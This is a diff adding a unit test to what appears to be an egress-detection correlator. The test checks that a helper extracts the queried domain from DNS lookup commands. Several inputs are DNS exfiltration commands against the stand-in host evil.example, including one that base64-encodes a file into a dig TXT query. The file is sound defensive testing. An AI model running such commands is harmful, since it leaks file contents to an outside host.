@@ -1,6 +1,6 @@
 import { test } from 'node:test';
 import assert from 'node:assert/strict';
-import { Correlator, ENV_DUMP } from '../src/detection/correlation.ts';
+import { Correlator, ENV_DUMP, dnsLookupName } from '../src/detection/correlation.ts';
 
 const T0 = 1_800_000_000_000;
 
@@ -67,4 +67,12 @@ test('item 7: "mark as expected" exceptions apply to the secret and destination 
   const r = c.score('s', { ts: T0 + 1000, host: 'api.deploy.example.org', port: 443, bytes_out: 10, via: 'proxy', method: 'POST', event_id: null })!;
   assert.ok(r.score < 80 && r.expected);
   assert.ok(c.score('s', { ts: T0 + 2000, host: 'other.example.net', port: 443, bytes_out: 10, via: 'proxy', method: 'POST', event_id: null })!.score >= 80);
+});
+
+test('WSJ-9: the queried name of a DNS lookup command is the egress destination', () => {
+  assert.equal(dnsLookupName('nslookup AAAA.evil.example'), 'aaaa.evil.example');
+  assert.equal(dnsLookupName('dig +short TXT $(base64 f | head -c 9).x.evil.example'), '9).x.evil.example');
+  assert.equal(dnsLookupName('host -t txt lbl.evil.example'), 'lbl.evil.example');
+  assert.equal(dnsLookupName('powershell -c "Resolve-DnsName -Name lbl.ps.evil.example -Type TXT"'), 'lbl.ps.evil.example');
+  assert.equal(dnsLookupName('ls -la'), null);
 });
